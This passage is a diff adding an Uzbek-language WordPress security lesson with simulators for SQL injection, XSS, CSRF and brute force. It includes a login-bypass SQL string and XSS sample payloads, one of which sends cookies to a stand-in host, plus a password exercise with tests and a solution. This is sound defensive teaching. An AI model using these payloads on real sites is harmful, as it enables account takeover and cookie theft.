@@ -1,0 +1,630 @@
+<!--meta
+{
+  "lead": "WordPress internetdagi saytlarning juda katta qismida ishlaydi — shuning uchun u buzg‘unchilar uchun ham eng «qiziq» nishon. Ko‘pchilik hujumlar qo‘lda emas, <b>botlar</b> tomonidan avtomatik bajariladi: ular eski plagin, kuchsiz parol yoki himoyasiz formani qidiradi. Bu darsda to‘rtta klassik zaiflik — <b>SQL injection, XSS, CSRF va brute force</b> — qanday ishlashini xavfsiz simulyatorlarda ko‘rasiz, keyin <b>SSL, login himoyasi, ikki faktorli autentifikatsiya</b> va <b>xavfsizlik plaginlari</b> bilan ulardan himoyalanishni o‘rganasiz.",
+  "goals": [
+    "SQL injection, XSS, CSRF va brute force hujumlarining mexanizmini misol bilan tushuntira olasiz",
+    "WordPress’dagi himoya vositalarini ($wpdb->prepare, esc_html/esc_attr/esc_url, wp_kses, nonce, current_user_can) qo‘llash joyini aniqlay olasiz",
+    "parol kuchini (entropiya) baholab, brute force’ga qarshi choralarni hisob-kitob bilan asoslay olasiz",
+    "SSL/TLS va HTTPS’ning vazifasini, HTTP’dan HTTPS’ga o‘tish bosqichlarini tushuntira olasiz",
+    "ikki faktorli autentifikatsiya (TOTP) qanday ishlashini tushuntira olasiz",
+    "wp-config.php va server darajasidagi asosiy «qattiqlashtirish» (hardening) sozlamalarini sanay olasiz",
+    "xavfsizlik plaginlarini (Wordfence, Sucuri, Solid Security, Limit Login Attempts Reloaded, WP 2FA) vazifasiga qarab tanlay olasiz"
+  ],
+  "z": "Qal’a devorini tiklaymiz",
+  "pyto": "Muhim: bu darsdagi hujumlarni faqat <b>o‘z kompyuteringizdagi</b> o‘quv saytda (LocalWP/XAMPP) sinang. Birovning saytida ruxsatsiz «sinash» — axborot texnologiyalari sohasidagi huquqbuzarlik, qonun bilan jazolanadi. Himoyachi bo‘lish uchun hujumni tushunish kerak — lekin faqat o‘z maydoningizda."
+}
+-->
+<div class="hook"><b class="q">Kecha ochilgan sayt ertalab nega «buzilgan»?</b><p>Talaba portfolio saytini internetga chiqardi: login — <code>admin</code>, parol — <code>admin123</code>, plaginlar bir yildan beri yangilanmagan. Bir kecha ichida botlar saytni topdi, parolni tanladi va bosh sahifaga begona reklama joyladi. Hech kim uni «nishonga olmagan» — botlar internetdagi barcha saytlarni ketma-ket tekshiradi. Xavfsizlik — «meni kim buzadi?» degan savol emas, <b>«qachon tekshirishadi?»</b> degan savol. Bugun himoya devorini qurishni o‘rganamiz.</p></div>
+
+<section class="sec" data-toc="Tayanch iboralar" data-sub="Lug‘at">
+  <h2>Tayanch iboralar</h2>
+  <p class="lead-p">Avval o‘zingiz eslang, keyin kartani bosing.</p>
+  <div class="w-flip" data-title="10 ta asosiy atama"><script type="application/json">
+  [
+   {"t":"Zaiflik (vulnerability)","d":"Dastur yoki sozlamadagi xato bo‘lib, hujumchi undan ruxsatsiz harakat uchun foydalanishi mumkin."},
+   {"t":"SQL injection (SQLi)","d":"Foydalanuvchi kiritgan matn SQL so‘rovning bir qismiga aylanib, so‘rov mantiqini o‘zgartiradigan hujum."},
+   {"t":"XSS (Cross-Site Scripting)","d":"Saytga begona JavaScript kodini joylash: u boshqa foydalanuvchilar brauzerida sayt nomidan bajariladi."},
+   {"t":"CSRF (Cross-Site Request Forgery)","d":"Tizimga kirgan foydalanuvchi brauzeri orqali uning xabarisiz so‘rov yuborish (masalan, yashirin forma)."},
+   {"t":"Nonce","d":"WordPress’da CSRF’dan himoya qiluvchi, vaqt bilan cheklangan maxsus token. Forma va havolalarga qo‘shiladi."},
+   {"t":"Brute force","d":"Parolni barcha variantlarni (yoki mashhur parollar lug‘atini) ketma-ket sinash orqali topish."},
+   {"t":"SSL/TLS, HTTPS","d":"Brauzer va server orasidagi trafikni shifrlovchi protokol. HTTPS — TLS ustidagi HTTP; manzil satrida qulf belgisi."},
+   {"t":"2FA / TOTP","d":"Ikki faktorli autentifikatsiya: parol + ikkinchi isbot. TOTP — ilovada har 30 soniyada yangilanadigan 6 xonali kod."},
+   {"t":"WAF","d":"Web Application Firewall — veb-ilova xavfsizlik devori: zararli so‘rovlarni saytga yetmasidan to‘xtatadi."},
+   {"t":"Hardening (qattiqlashtirish)","d":"Tizimdagi keraksiz imkoniyatlarni o‘chirish va sozlamalarni xavfsiz holatga keltirish jarayoni."}
+  ]
+  </script></div>
+</section>
+
+<section class="sec" data-toc="Umumiy zaifliklar" data-sub="11.1-mavzu">
+  <h2>Umumiy zaifliklar (SQL injection, XSS, CSRF, brute force)</h2>
+  <p class="lead-p">WordPress yadrosining o‘zi odatda tez yamaladi. Statistikada zaifliklarning katta qismi <b>plaginlar va mavzularda</b>, hamda <b>inson xatolari</b>da (kuchsiz parol, yangilanmagan dastur) topiladi. Avval hujumlarni tanib olaylik.</p>
+
+  <figure class="fig">
+    <svg viewBox="0 0 700 200" role="img" aria-label="To‘rt hujum va ularning nishoni">
+      <g font-family="Inter, sans-serif" font-size="13">
+        <rect x="270" y="70" width="160" height="60" rx="14" fill="#3858E9" fill-opacity=".14" stroke="#3858E9" stroke-width="2"/>
+        <text x="350" y="97" text-anchor="middle" font-weight="700" fill="#1E3A8A">WordPress sayt</text><text x="350" y="116" text-anchor="middle" fill="#475569" font-size="12">PHP + MySQL</text>
+        <rect x="10" y="10" width="200" height="56" rx="10" fill="#DC2626" fill-opacity=".10" stroke="#DC2626"/><text x="110" y="34" text-anchor="middle" font-weight="700" fill="#991B1B">SQL injection</text><text x="110" y="53" text-anchor="middle" fill="#475569" font-size="11.5">nishon: ma’lumotlar bazasi</text>
+        <rect x="490" y="10" width="200" height="56" rx="10" fill="#EA580C" fill-opacity=".10" stroke="#EA580C"/><text x="590" y="34" text-anchor="middle" font-weight="700" fill="#9A3412">XSS</text><text x="590" y="53" text-anchor="middle" fill="#475569" font-size="11.5">nishon: boshqa foydalanuvchilar</text>
+        <rect x="10" y="134" width="200" height="56" rx="10" fill="#7C3AED" fill-opacity=".10" stroke="#7C3AED"/><text x="110" y="158" text-anchor="middle" font-weight="700" fill="#5B21B6">CSRF</text><text x="110" y="177" text-anchor="middle" fill="#475569" font-size="11.5">nishon: kirgan admin sessiyasi</text>
+        <rect x="490" y="134" width="200" height="56" rx="10" fill="#B45309" fill-opacity=".10" stroke="#B45309"/><text x="590" y="158" text-anchor="middle" font-weight="700" fill="#92400E">Brute force</text><text x="590" y="177" text-anchor="middle" fill="#475569" font-size="11.5">nishon: login sahifasi</text>
+        <path d="M210 50 L270 85 M490 50 L430 85 M210 160 L270 118 M490 160 L430 118" stroke="#94A3B8" stroke-width="2" stroke-dasharray="5 4"/>
+      </g>
+    </svg>
+    <figcaption><b>11.1-rasm.</b> To‘rt klassik hujum va ularning asosiy nishoni</figcaption>
+  </figure>
+
+  <h3>1. SQL injection: «so‘rovni o‘g‘irlash»</h3>
+  <p>Dasturchi foydalanuvchi kiritgan qiymatni SQL satriga <b>to‘g‘ridan-to‘g‘ri yopishtirsa</b>, maxsus belgilar (<code>'</code>, <code>--</code>, <code>OR</code>) so‘rov mantiqini o‘zgartiradi. Natijada hujumchi login-parolsiz kiradi, boshqa jadvallarni o‘qiydi yoki ma’lumotni o‘chiradi.</p>
+  <div class="grid c2">
+    <div class="card"><h4 style="margin-top:0;color:var(--bad)">✕ Zaif kod</h4><pre class="code"><span class="tn">$id</span>  = <span class="tn">$_GET</span>[<span class="ts">'id'</span>];
+<span class="tn">$row</span> = <span class="tn">$wpdb</span>-&gt;<span class="tb">get_row</span>(
+  <span class="ts">"SELECT * FROM {$wpdb-&gt;posts}
+   WHERE ID = $id"</span> );
+<span class="tc">// ?id=1 OR 1=1  → barcha postlar</span></pre></div>
+    <div class="card"><h4 style="margin-top:0;color:var(--ok)">✓ Xavfsiz kod</h4><pre class="code"><span class="tn">$id</span>  = <span class="tb">absint</span>( <span class="tn">$_GET</span>[<span class="ts">'id'</span>] ?? <span class="tn">0</span> );
+<span class="tn">$row</span> = <span class="tn">$wpdb</span>-&gt;<span class="tb">get_row</span>( <span class="tn">$wpdb</span>-&gt;<span class="tb">prepare</span>(
+  <span class="ts">"SELECT * FROM {$wpdb-&gt;posts}
+   WHERE ID = %d"</span>, <span class="tn">$id</span> ) );
+<span class="tc">// %d — faqat butun son o‘tadi</span></pre></div>
+  </div>
+
+  <p>Quyidagi simulyatorda eski, zaif yozilgan «maxsus login formasi» bor. Login sifatida <code>admin</code>, parol sifatida <code>' OR '1'='1</code> kiriting va ikki rejimni solishtiring.</p>
+  <div class="card" id="m11-sqli">
+    <style>
+      #m11-sqli .m11s-g{display:grid;grid-template-columns:1fr 1fr auto;gap:8px;align-items:end}
+      @media (max-width:700px){#m11-sqli .m11s-g{grid-template-columns:1fr}}
+      #m11-sqli label{font-size:.8rem;color:var(--text-2);display:block;margin-bottom:3px}
+      #m11-sqli input[type=text]{width:100%;font:inherit;font-family:var(--f-mono);padding:7px 9px;border-radius:8px;border:1px solid var(--line-2);background:var(--surface);color:var(--text)}
+      #m11-sqli .m11s-mode{display:flex;gap:14px;margin:10px 0;font-size:.9rem;flex-wrap:wrap}
+      #m11-sqli pre{white-space:pre-wrap;font-size:.8rem;margin:0}
+      #m11-sqli pre .inj{background:rgba(220,38,38,.35);color:#fff;border-radius:3px}
+      #m11-sqli .m11s-out{margin-top:8px;padding:10px 12px;border-radius:10px;font-weight:600}
+      #m11-sqli .m11s-out.bad{background:rgba(220,38,38,.12);border:1px solid var(--bad);color:var(--bad)}
+      #m11-sqli .m11s-out.ok{background:rgba(5,150,105,.10);border:1px solid var(--ok);color:var(--ok)}
+    </style>
+    <h4 style="margin-top:0">:ik-baza: SQL injection laboratoriyasi</h4>
+    <div class="m11s-g">
+      <div><label>Login</label><input type="text" class="m11s-l" value="admin" aria-label="login"></div>
+      <div><label>Parol</label><input type="text" class="m11s-p" value="" placeholder="' OR '1'='1" aria-label="parol"></div>
+      <div><button type="button" class="btn sm primary m11s-go">Kirish</button></div>
+    </div>
+    <div class="m11s-mode"><label style="font-size:.9rem;color:var(--text)"><input type="radio" name="m11s-r" value="cat" checked> Zaif: satrlarni ulash (konkatenatsiya)</label><label style="font-size:.9rem;color:var(--text)"><input type="radio" name="m11s-r" value="prep"> Xavfsiz: <code>$wpdb-&gt;prepare()</code></label></div>
+    <pre class="code m11s-sql">…</pre>
+    <div class="m11s-out ok">Natija shu yerda chiqadi</div>
+  </div>
+  <script>
+  (function(){
+    var w=document.getElementById('m11-sqli'); if(!w) return;
+    var U=[['admin','Sardor','Qwe!7rty-Lola'],['malika','Malika','bahor-2026-Gul'],['dilnoza','Dilnoza','Kitob#Qalam9']];
+    function esc(s){ return s.replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;'); }
+    function run(){
+      var l=w.querySelector('.m11s-l').value, p=w.querySelector('.m11s-p').value, m=w.querySelector('input[name="m11s-r"]:checked').value;
+      var sql=w.querySelector('.m11s-sql'), out=w.querySelector('.m11s-out');
+      if(m==='cat'){
+        sql.innerHTML="SELECT * FROM wp_users\nWHERE user_login = '<span class=\"inj\">"+esc(l)+"</span>'\n  AND user_pass  = '<span class=\"inj\">"+esc(p)+"</span>'";
+        var injP=/'\s*or\s*'?1'?\s*=\s*'?1/i.test(p)||/'\s*or\s*1\s*=\s*1/i.test(p), injL=/'\s*(--|#)/.test(l)||/'\s*or\s*'?1'?\s*=\s*'?1/i.test(l);
+        if(injP||injL){ out.className='m11s-out bad'; out.textContent='Kirish muvaffaqiyatli! Shart har doim TRUE bo‘lib qoldi: so‘rov '+(injP?U.length+' ta foydalanuvchini qaytardi va dastur birinchisini — «'+U[0][1]+'» (administrator)ni kiritdi.':'parol tekshiruvi izohga (--) aylanib, o‘chib ketdi.'); return; }
+      } else {
+        sql.textContent="$wpdb->prepare( \"SELECT * FROM wp_users WHERE user_login = %s AND user_pass = %s\", $login, $parol )\n→ … WHERE user_login = '"+l.replace(/'/g,"\\'")+"' AND user_pass = '"+p.replace(/'/g,"\\'")+"'";
+      }
+      var f=U.filter(function(u){ return u[0]===l&&u[2]===p; });
+      if(f.length){ out.className='m11s-out ok'; out.textContent='Kirish muvaffaqiyatli: '+f[0][1]+' (to‘g‘ri login va parol).'; }
+      else { out.className='m11s-out ok'; out.textContent='Login yoki parol noto‘g‘ri. '+(m==='prep'&&/'/.test(l+p)?'Qo‘shtirnoq qochirildi (\\\') — u endi oddiy belgi, SQL buyrug‘i emas.':''); }
+    }
+    w.querySelector('.m11s-go').addEventListener('click',run);
+    w.querySelectorAll('input').forEach(function(i){ i.addEventListener('input',run); i.addEventListener('change',run); }); run();
+  })();
+  </script>
+  <div class="callout note"><span class="ct">Haqiqatda</span><p>WordPress parollarni ochiq saqlamaydi — <code>user_pass</code> ustunida faqat <b>xesh</b> turadi (yangi versiyalarda bcrypt), shuning uchun haqiqiy login aynan bunday tekshirilmaydi. Simulyator — maxsus yozilgan zaif formalar (afsuski, eski plaginlarda uchraydi) qanday buzilishini ko‘rsatish uchun soddalashtirilgan model.</p></div>
+
+  <p>Endi xuddi shu hujumni haqiqiy SQL dvigatelida ko‘ring. Ikkinchi so‘rovda hujumchi «parol» o‘rniga <code>' OR '1'='1</code> yozgandan keyin hosil bo‘lgan satr bor. Ishga tushiring va natijalar sonini solishtiring.</p>
+  <div class="w-sql" data-title="Injection’ni o‘z ko‘zingiz bilan ko‘ring" data-desc="Birinchi so‘rov — oddiy kirish urinishi (0 qator). Ikkinchisi — injection bilan (barcha qatorlar). AND va OR ustuvorligi tufayli shart har bir qator uchun TRUE.">
+  <script type="text/plain" class="baza">
+CREATE TABLE wp_users (ID INTEGER PRIMARY KEY, user_login TEXT, user_pass TEXT, display_name TEXT);
+INSERT INTO wp_users VALUES (1,'admin','Qwe!7rty-Lola','Sardor'),(2,'malika','bahor-2026-Gul','Malika'),(3,'dilnoza','Kitob#Qalam9','Dilnoza');
+  </script>
+  <script type="text/plain" class="kod">
+-- 1) Oddiy urinish: login admin, parol 12345
+SELECT ID, user_login, display_name FROM wp_users
+WHERE user_login = 'admin' AND user_pass = '12345';
+
+-- 2) Injection: parol maydoniga  ' OR '1'='1  yozildi
+SELECT ID, user_login, display_name FROM wp_users
+WHERE user_login = 'admin' AND user_pass = '' OR '1'='1';
+  </script></div>
+
+  <h3>2. XSS: begona skript sizning saytingizda</h3>
+  <p>Izoh, qidiruv yoki profil maydoniga kiritilgan HTML <b>qochirilmasdan</b> sahifaga chiqarilsa, brauzer uni kod sifatida bajaradi. Hujumchi skripti administrator brauzerida ishlasa, u admin nomidan amallar bajarishi (masalan, yangi administrator yaratishi) mumkin. Uch turi bor: <b>saqlanadigan</b> (stored — izohda), <b>aks ettiriladigan</b> (reflected — URL parametrida) va <b>DOM-based</b> (sahifa JS kodida).</p>
+
+  <div class="table-wrap"><div class="cap">11.1-jadval. WordPress’da chiqishni qochirish (escaping) funksiyalari</div>
+  <table><thead><tr><th>Funksiya</th><th>Qayerda</th><th>Misol</th></tr></thead><tbody>
+    <tr><td><code>esc_html()</code></td><td>HTML matn ichida</td><td><code>&lt;h2&gt;&lt;?php echo esc_html( $nom ); ?&gt;&lt;/h2&gt;</code></td></tr>
+    <tr><td><code>esc_attr()</code></td><td>Atribut qiymatida</td><td><code>value="&lt;?php echo esc_attr( $q ); ?&gt;"</code></td></tr>
+    <tr><td><code>esc_url()</code></td><td><code>href</code>, <code>src</code></td><td><code>javascript:</code> sxemasini kesib tashlaydi</td></tr>
+    <tr><td><code>esc_js()</code></td><td>Inline JS satrida</td><td>Kam ishlatiladi; ma’lumotni <code>wp_json_encode()</code> bilan uzatish yaxshiroq</td></tr>
+    <tr><td><code>wp_kses_post()</code></td><td>Ruxsat etilgan HTML (maqola matni)</td><td><code>&lt;b&gt;</code>, <code>&lt;a&gt;</code> qoladi, <code>&lt;script&gt;</code> olib tashlanadi</td></tr>
+    <tr><td><code>sanitize_text_field()</code></td><td><b>Kirishda</b> tozalash</td><td>Formadan kelgan matnni saqlashdan oldin</td></tr>
+  </tbody></table></div>
+  <div class="callout tip"><span class="ct">Qoida</span><p><b>«Kirishda tozala (sanitize), chiqishda qochir (escape)».</b> Ma’lumot bazaga kirayotganda <code>sanitize_*()</code>, sahifaga chiqayotganda — joyiga mos <code>esc_*()</code>. Qochirish chiqishga <b>iloji boricha yaqin</b> joyda bo‘lsin.</p></div>
+
+  <div class="card" id="m11-xss">
+    <style>
+      #m11-xss textarea{width:100%;min-height:60px;font:inherit;font-family:var(--f-mono);font-size:.85rem;padding:8px;border-radius:8px;border:1px solid var(--line-2);background:var(--surface);color:var(--text)}
+      #m11-xss .m11x-pre{display:flex;flex-wrap:wrap;gap:6px;margin:6px 0}
+      #m11-xss .m11x-g{display:grid;grid-template-columns:1fr 1fr;gap:10px;margin-top:8px}
+      @media (max-width:700px){#m11-xss .m11x-g{grid-template-columns:1fr}}
+      #m11-xss .m11x-c{border:1px solid var(--line-2);border-radius:10px;padding:10px;font-size:.88rem;background:var(--surface)}
+      #m11-xss .m11x-c h5{margin:0 0 6px;font-size:.85rem}
+      #m11-xss .m11x-src{font-family:var(--f-mono);font-size:.75rem;background:var(--code-bg);color:#cbd5e1;padding:6px 8px;border-radius:6px;white-space:pre-wrap;word-break:break-all;margin-top:6px}
+      #m11-xss .m11x-alarm{margin-top:6px;padding:6px 8px;border-radius:6px;background:rgba(220,38,38,.14);color:var(--bad);font-weight:600;font-size:.82rem}
+      #m11-xss .m11x-safe{margin-top:6px;padding:6px 8px;border-radius:6px;background:rgba(5,150,105,.12);color:var(--ok);font-weight:600;font-size:.82rem}
+    </style>
+    <h4 style="margin-top:0">:ik-chat: XSS laboratoriyasi: izoh qoldiring</h4>
+    <p style="margin:0 0 6px;font-size:.9rem">Tayyor namunalardan birini tanlang yoki o‘zingiz yozing. Vidjet kodni <b>bajarmaydi</b> — faqat zaif va himoyalangan sayt brauzerda nima qilishini ko‘rsatadi.</p>
+    <div class="m11x-pre"></div>
+    <textarea class="m11x-in" aria-label="izoh matni">Zo‘r maqola, rahmat!</textarea>
+    <div class="m11x-g">
+      <div class="m11x-c"><h5 style="color:var(--bad)">Zaif chiqish: <code>echo $izoh;</code></h5><div class="m11x-r1"></div></div>
+      <div class="m11x-c"><h5 style="color:var(--ok)">Himoyalangan: <code>echo esc_html( $izoh );</code></h5><div class="m11x-r2"></div></div>
+    </div>
+  </div>
+  <script>
+  (function(){
+    var w=document.getElementById('m11-xss'); if(!w) return;
+    var P=[['Oddiy izoh','Zo‘r maqola, rahmat!'],['Qalin matn','Juda <b>muhim</b> mavzu'],['Skript','<script>fetch("https://yomon.example/?c="+document.cookie)</'+'script>'],['Rasm + onerror','<img src=x onerror="alert(\'XSS\')">'],['Yolg‘on havola','<a href="javascript:alert(1)">Sovg‘ani olish</a>']];
+    var inp=w.querySelector('.m11x-in'), pre=w.querySelector('.m11x-pre');
+    function esc(s){ return s.replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;').replace(/'/g,'&#039;'); }
+    P.forEach(function(p){ var b=document.createElement('button'); b.type='button'; b.className='btn sm'; b.textContent=p[0]; b.addEventListener('click',function(){ inp.value=p[1]; upd(); }); pre.appendChild(b); });
+    function danger(s){
+      var r=[];
+      if(/<script/i.test(s)) r.push('&lt;script&gt; bloki bajariladi — cookie yoki sahifa ma’lumoti begona serverga yuboriladi');
+      if(/\son[a-z]+\s*=/i.test(s)) r.push('hodisa atributi ('+(s.match(/\s(on[a-z]+)\s*=/i)||['',''])[1]+') kodni ishga tushiradi');
+      if(/javascript:/i.test(s)) r.push('javascript: havolasi bosilganda kod bajariladi');
+      if(/<iframe|<object|<embed/i.test(s)) r.push('begona sahifa/obyekt joylanadi');
+      return r;
+    }
+    function upd(){
+      var s=inp.value, d=danger(s), r1=w.querySelector('.m11x-r1'), r2=w.querySelector('.m11x-r2');
+      var vis=s.replace(/<script[\s\S]*?<\/script>/gi,'').replace(/<(?!\/?(b|i|strong|em)>)[^>]*>/gi,'');
+      r1.innerHTML='<div class="m11x-v"></div>'+(d.length?'<div class="m11x-alarm">✕ Brauzer: '+d.join('; ')+'</div>':'<div class="m11x-safe">Xavfli kod topilmadi</div>')+'<div class="m11x-src"></div>';
+      r1.querySelector('.m11x-v').innerHTML=vis.replace(/<(?!\/?(b|i|strong|em)>)/gi,'&lt;') || '<i style="color:var(--muted)">(ko‘rinmaydigan element)</i>';
+      r1.querySelector('.m11x-src').textContent='HTML: '+s;
+      r2.innerHTML='<div class="m11x-v2"></div><div class="m11x-safe">✓ Teglar matnga aylandi — hech narsa bajarilmaydi</div><div class="m11x-src"></div>';
+      r2.querySelector('.m11x-v2').textContent=s;
+      r2.querySelector('.m11x-src').textContent='HTML: '+esc(s);
+    }
+    inp.addEventListener('input',upd); upd();
+  })();
+  </script>
+  <div class="callout info"><span class="ct">Bilasizmi?</span><p>WordPress’da <code>unfiltered_html</code> imkoniyati bor: u faqat bitta saytli o‘rnatishda administrator va muharrirga beriladi va ularga maqolaga istalgan HTML (shu jumladan skript) yozishga ruxsat beradi. Muallif va ishtirokchining matni esa avtomatik <code>wp_kses</code> filtridan o‘tadi. Shuning uchun muharrir hisobining paroli administrator paroli kabi qimmat.</p></div>
+
+  <h3>3. CSRF: sizning nomingizdan yuborilgan so‘rov</h3>
+  <p>Admin panelga kirgan holda boshqa saytda «Siz iPhone yutdingiz!» sahifasini ochdingiz. O‘sha sahifada yashirin forma bor — u brauzeringiz orqali saytingizga «yangi administrator yarat» so‘rovini yuboradi. Brauzer cookie’larni o‘zi qo‘shadi, server esa so‘rovni <b>siz</b> yuborgan deb o‘ylaydi. Himoya — <b>nonce</b>: har bir forma ichida faqat saytning o‘zi bera oladigan, vaqt bilan cheklangan token.</p>
+  <pre class="code"><span class="code-cap">nonce bilan himoyalangan forma</span><span class="tc">&lt;!-- forma: token qo‘shiladi --&gt;</span>
+&lt;form method="post"&gt;
+  <span class="tk">&lt;?php</span> <span class="tb">wp_nonce_field</span>( <span class="ts">'bron_ochirish'</span>, <span class="ts">'_bron_nonce'</span> ); <span class="tk">?&gt;</span>
+  &lt;button&gt;Bronni o‘chirish&lt;/button&gt;
+&lt;/form&gt;
+
+<span class="tc">// ishlov beruvchi: 3 ta tekshiruv</span>
+<span class="tk">if</span> ( ! <span class="tb">isset</span>( <span class="tn">$_POST</span>[<span class="ts">'_bron_nonce'</span>] )
+  || ! <span class="tb">wp_verify_nonce</span>( <span class="tn">$_POST</span>[<span class="ts">'_bron_nonce'</span>], <span class="ts">'bron_ochirish'</span> ) ) {
+    <span class="tb">wp_die</span>( <span class="ts">'So‘rov eskirgan yoki soxta.'</span> );          <span class="tc">// 1) CSRF</span>
+}
+<span class="tk">if</span> ( ! <span class="tb">current_user_can</span>( <span class="ts">'manage_options'</span> ) ) {
+    <span class="tb">wp_die</span>( <span class="ts">'Ruxsat yo‘q.'</span> );                      <span class="tc">// 2) avtorizatsiya</span>
+}
+<span class="tn">$id</span> = <span class="tb">absint</span>( <span class="tn">$_POST</span>[<span class="ts">'bron_id'</span>] );                  <span class="tc">// 3) tozalash</span></pre>
+  <div class="w-order" data-title="Forma ishlov beruvchisining to‘g‘ri tartibi" data-desc="Admin paneldagi «saqlash» so‘rovini qabul qiluvchi kod qaysi tartibda tekshirishi kerak?"><script type="application/json">
+  ["Nonce’ni tekshirish: <code>wp_verify_nonce()</code> / <code>check_admin_referer()</code>","Huquqni tekshirish: <code>current_user_can()</code>","Kirish ma’lumotlarini tozalash: <code>sanitize_text_field()</code>, <code>absint()</code>","Bazaga yozish: <code>$wpdb-&gt;prepare()</code> yoki <code>update_option()</code>","Chiqishda qochirish: <code>esc_html()</code>"]
+  </script></div>
+
+  <h3>4. Brute force: parolni «terib» topish</h3>
+  <p>Botlar <code>wp-login.php</code> va <code>xmlrpc.php</code> manzillariga daqiqasiga yuzlab login–parol juftliklarini yuboradi: avval mashhur parollar lug‘ati (<code>123456</code>, <code>admin123</code>, <code>qwerty</code>), keyin barcha kombinatsiyalar. Kalkulyatorda parol uzunligi, belgilar turi va himoya choralarini o‘zgartirib, hujum qancha vaqt olishini ko‘ring.</p>
+
+  <div class="card" id="m11-brute">
+    <style>
+      #m11-brute .m11b-g{display:grid;grid-template-columns:1fr 1fr;gap:14px}
+      @media (max-width:700px){#m11-brute .m11b-g{grid-template-columns:1fr}}
+      #m11-brute label{display:block;font-size:.88rem;margin:4px 0}
+      #m11-brute input[type=range]{width:100%;accent-color:#3858E9}
+      #m11-brute .m11b-big{font:800 1.5rem var(--f-display);margin:6px 0}
+      #m11-brute .m11b-bar{height:12px;border-radius:999px;background:var(--surface-2);overflow:hidden}
+      #m11-brute .m11b-bar i{display:block;height:100%;border-radius:999px;transition:.3s}
+      #m11-brute .m11b-note{font-size:.85rem;color:var(--text-2);margin-top:6px}
+    </style>
+    <h4 style="margin-top:0">:ik-qulf: Brute force kalkulyatori</h4>
+    <div class="m11b-g">
+      <div>
+        <label>Parol uzunligi: <b class="m11b-lv">8</b> belgi</label><input type="range" min="4" max="20" value="8" class="m11b-len" aria-label="uzunlik">
+        <label><input type="checkbox" class="m11b-c" data-n="26" checked> kichik harflar (26)</label>
+        <label><input type="checkbox" class="m11b-c" data-n="26"> katta harflar (26)</label>
+        <label><input type="checkbox" class="m11b-c" data-n="10" checked> raqamlar (10)</label>
+        <label><input type="checkbox" class="m11b-c" data-n="33"> maxsus belgilar (33)</label>
+      </div>
+      <div>
+        <label><input type="radio" name="m11b-m" value="10" checked> Himoyasiz login: ~10 urinish/soniya</label>
+        <label><input type="radio" name="m11b-m" value="0.0033"> Limit Login: 4 urinish / 20 daqiqa bloklash</label>
+        <label><input type="checkbox" class="m11b-2fa"> Ikki faktorli autentifikatsiya (2FA) yoqilgan</label>
+        <div class="m11b-big">—</div>
+        <div class="m11b-bar"><i></i></div>
+        <div class="m11b-note"></div>
+      </div>
+    </div>
+  </div>
+  <script>
+  (function(){
+    var w=document.getElementById('m11-brute'); if(!w) return;
+    function fmt(s){
+      if(!isFinite(s)) return 'cheksiz';
+      var y=s/31557600;
+      if(s<60) return Math.max(1,Math.round(s))+' soniya';
+      if(s<3600) return Math.round(s/60)+' daqiqa';
+      if(s<86400) return Math.round(s/3600)+' soat';
+      if(y<1) return Math.round(s/86400)+' kun';
+      if(y<1e3) return Math.round(y)+' yil';
+      if(y<1e6) return Math.round(y/1e3)+' ming yil';
+      if(y<1e9) return Math.round(y/1e6)+' million yil';
+      return y.toExponential(1).replace('e+',' × 10^')+' yil';
+    }
+    function upd(){
+      var L=+w.querySelector('.m11b-len').value, n=0;
+      w.querySelector('.m11b-lv').textContent=L;
+      w.querySelectorAll('.m11b-c').forEach(function(c){ if(c.checked) n+=+c.dataset.n; });
+      var rate=+w.querySelector('input[name="m11b-m"]:checked').value, tfa=w.querySelector('.m11b-2fa').checked;
+      var big=w.querySelector('.m11b-big'), bar=w.querySelector('.m11b-bar i'), note=w.querySelector('.m11b-note');
+      if(!n){ big.textContent='Belgilar turini tanlang'; bar.style.width='0'; note.textContent=''; return; }
+      var bits=L*Math.log2(n), comb=Math.pow(n,L), t=comb/2/rate;
+      big.textContent=tfa?'Parol topilsa ham — kirish yo‘q':'≈ '+fmt(t);
+      var lvl=Math.min(100,bits/1.0);
+      bar.style.width=(tfa?100:lvl)+'%'; bar.style.background=tfa||bits>=60?'var(--ok)':bits>=40?'var(--warn)':'var(--bad)';
+      note.innerHTML='Kombinatsiyalar: '+n+'<sup>'+L+'</sup> ≈ '+comb.toExponential(2).replace('e+',' × 10^')+' · entropiya ≈ '+Math.round(bits)+' bit. O‘rtacha hujumchi kombinatsiyalarning yarmini sinashi kerak.'+(tfa?' 2FA: hujumchida telefoningizdagi 30 soniyalik kod yo‘q.':'')+' <i>Lug‘atdagi parol (masalan, admin123) bir necha soniyada topiladi — formula faqat tasodifiy parollar uchun.</i>';
+    }
+    w.querySelectorAll('input').forEach(function(i){ i.addEventListener('input',upd); i.addEventListener('change',upd); }); upd();
+  })();
+  </script>
+
+  <div class="w-py" data-title="Parol kuchi baholagichi" data-stdin="T0g#ri-Kalit!" data-desc="Parol kiritiladi. Undagi belgilar turlariga qarab alifbo hajmini (kichik 26, katta 26, raqam 10, boshqa belgi 33) va entropiyani hisoblang: bit = int(uzunlik × log2(alifbo)). Agar parolda mashhur so‘z (MASHHUR ro‘yxatidan, katta-kichik harfsiz) bo‘lsa — «kuchsiz (mashhur so‘z bor)», aks holda bit &lt; 40 — «kuchsiz», &lt; 60 — «o‘rtacha», qolgani — «kuchli». Format: «13 belgi, alifbo 95, 85 bit: kuchli».">
+  <script type="text/plain" class="kod">
+import math
+MASHHUR = ["parol", "password", "qwerty", "12345", "admin", "andijon"]
+
+p = input()
+# 1) alifbo hajmini hisoblang
+# 2) bit = int(len(p) * math.log2(alifbo))
+# 3) baho va natijani chiqaring
+  </script>
+  <script type="application/json" class="testlar">[{"in":"T0g#ri-Kalit!","out":"13 belgi, alifbo 95, 85 bit: kuchli"},{"in":"olma-uzum-anor-behi","out":"19 belgi, alifbo 59, 111 bit: kuchli","nom":"parol-ibora"},{"in":"Salom12","out":"7 belgi, alifbo 62, 41 bit: o‘rtacha"},{"in":"xyzw","out":"4 belgi, alifbo 26, 18 bit: kuchsiz"},{"in":"Andijon2026","out":"11 belgi, alifbo 62, 65 bit: kuchsiz (mashhur so‘z bor)","nom":"bit ko‘p, lekin lug‘atda"},{"in":"12345678","out":"8 belgi, alifbo 10, 26 bit: kuchsiz (mashhur so‘z bor)"}]</script>
+  <script type="text/plain" class="yechim">
+import math
+MASHHUR = ["parol", "password", "qwerty", "12345", "admin", "andijon"]
+
+p = input()
+alifbo = 0
+if any(c.islower() for c in p): alifbo += 26
